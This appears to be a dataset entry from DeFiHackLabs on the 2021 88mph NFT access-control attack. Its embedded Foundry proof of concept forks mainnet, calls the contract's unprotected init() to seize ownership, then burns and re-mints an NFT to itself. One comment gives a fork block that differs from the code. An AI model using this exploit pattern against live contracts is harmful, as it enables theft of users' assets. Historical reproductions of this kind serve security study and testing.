@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20210607_88mph_nft",
+  "slug": "88mphnft_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "88mph NFT",
+  "attack_date": "2021-06-07",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "88mph NFT - Access control",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    I88mph mphNFT = I88mph(0xF0b7DE03134857391d8D43Ed48e20EDF21461097);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 12_516_705); //fork mainnet at block 13715025\n    }\n\n    function testExploit() public {\n        console.log(\"Before exploiting, NFT contract owner:\", mphNFT.owner());\n        /*\n    The vulnerability was an unprotected init() function in the code of these specific pools\n    function init() public {\n        require(!initialized, \"MPHToken: initialized\");\n        initialized = true;\n\n        _transferOwnership(msg.sender);\n    }\n\n        */\n        mphNFT.init(address(this), \"0\", \"0\"); // exploit here, change owner to this contract address\n        console.log(\"After exploiting, NFT contract owner:\", mphNFT.owner());\n        console.log(\"NFT Owner of #1: \", mphNFT.ownerOf(1));\n        mphNFT.burn(1); //burn the token 1\n        cheats.expectRevert(bytes(\"ERC721: owner query for nonexistent token\"));\n        console.log(\"After burning: NFT Owner of #1: \", mphNFT.ownerOf(1)); // token burned, nonexistent token\n        mphNFT.mint(address(this), 1); // mint a new token 1\n        console.log(\"After exploiting: NFT Owner of #1: \", mphNFT.ownerOf(1)); // token 1 now owned by us\n    }\n\n    function onERC721Received(address, address, uint256, bytes memory) public returns (bytes4) {\n        return this.onERC721Received.selector;\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2021-06/88mph_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
